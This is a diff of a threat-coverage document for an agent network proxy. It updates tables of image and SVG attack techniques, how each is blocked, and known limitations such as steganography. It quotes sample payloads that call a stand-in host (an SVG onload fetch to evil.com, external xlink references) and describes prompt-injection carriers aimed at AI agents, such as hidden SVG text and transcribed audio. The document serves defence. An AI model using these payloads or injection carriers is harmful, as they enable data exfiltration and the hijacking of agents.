@@ -202,16 +202,16 @@ These techniques use media responses or SVG content to deliver payloads.
 
 | Technique | Example | Status | How |
 |-----------|---------|--------|-----|
-| EXIF metadata exfiltration | Secret in JPEG EXIF comment field | Tested | JPEG APP1/APP2/APP13 segments stripped; PNG tEXt/iTXt/zTXt/eXIf chunks stripped |
+| Secret uploaded in image metadata | Key in a JPEG EXIF or comment field, or a PNG `tEXt` field | Tested | Request body scanning reads the uploaded bytes and refuses the request |
 | SVG foreignObject injection | `<foreignObject>` with embedded HTML instructions | Tested | Whole SVG refused (403, `media_policy`); `<foreignObject>` is not on the drawing allowlist |
 | SVG event handler injection | `<rect onload="fetch('evil.com')">` | Tested | Whole SVG refused (403, `media_policy`); any `on*` attribute fails validation |
 | SVG external reference | `<use xlink:href="https://evil.com/x.svg">` | Tested | Whole SVG refused (403, `media_policy`); an external fetching reference fails validation, local `#id` references are accepted |
-| SVG hidden text injection | `<text style="opacity:0">injection payload</text>` | Tested | Hidden text elements with `opacity:0`, `display:none`, or `visibility:hidden` stripped |
+| SVG hidden text injection | `<text style="opacity:0">injection payload</text>` | Tested | When Browser Shield handles the host, text elements with `opacity:0`, `display:none`, or `visibility:hidden` are removed. Otherwise, a passing SVG keeps its text |
 | SVG script injection | `<script>evil()</script>` in SVG | Tested | Whole SVG refused (403, `media_policy`); `<script>` is an active element |
 | SVG animation injection | `<set attributeName="href" to="evil.com">` | Tested | Whole SVG refused (403, `media_policy`); an animation targeting a non-drawing attribute fails validation |
 | Audio/video as injection carrier | Prompt injection via ASR transcription of audio | Mitigated | Audio and video responses stripped by default (`strip_audio: true`, `strip_video: true`) |
 | Decompression bomb | 1KB compressed image expands to 10GB | Tested | `max_image_bytes` enforced before any parsing (default 5 MiB) |
-| SVG as image bypass | Serve SVG as `image/svg+xml` to bypass image-specific scanning | Tested | `image/svg+xml` rejected from `allowed_image_types`; SVG is delivered only after complete Browser Shield validation, and is refused whenever Shield is disabled (the default) |
+| SVG as image bypass | Serve SVG as `image/svg+xml` to bypass image-specific scanning | Tested | `image/svg+xml` rejected from `allowed_image_types`; SVG is delivered only after the complete SVG check passes, with Browser Shield on or off |
 
 ## Known Limitations
 
@@ -224,7 +224,7 @@ These are things pipelock does not protect against. If your threat model include
 | **Process-level attacks** | Pipelock is a network proxy, not a sandbox. If the agent can exec arbitrary processes, those processes can bypass the proxy. | Pair with an OS sandbox (Docker, gVisor, Firecracker). See [comparison](comparison.md). |
 | **Non-HTTP exfiltration** | Agent writes to cloud-synced folder, clipboard, stdout, or subprocess that doesn't use the proxy. | Container network isolation (see [deployment recipes](guides/deployment-recipes.md)). |
 | **Model compromise** | If the model itself is fine-tuned to be malicious, pipelock can't distinguish legitimate from malicious intent. | Defense in depth. Pipelock catches the network-visible symptoms. |
-| **Steganography (pixel-level)** | Data hidden in image pixels, timing channels, or LSBs of audio/video. | Beyond content inspection. Requires specialized analysis. Media policy strips EXIF/XMP/IPTC/ICC metadata from JPEG and text/eXIf chunks from PNG (eliminating metadata-based steganography), but pixel-level encoding remains out of scope. |
+| **Steganography (pixel-level)** | Data hidden in image pixels, timing channels, or LSBs of audio/video. | Beyond content inspection. Requires specialized analysis. Pixel-level encoding is out of scope. |
 
 ### Architectural Limits
 
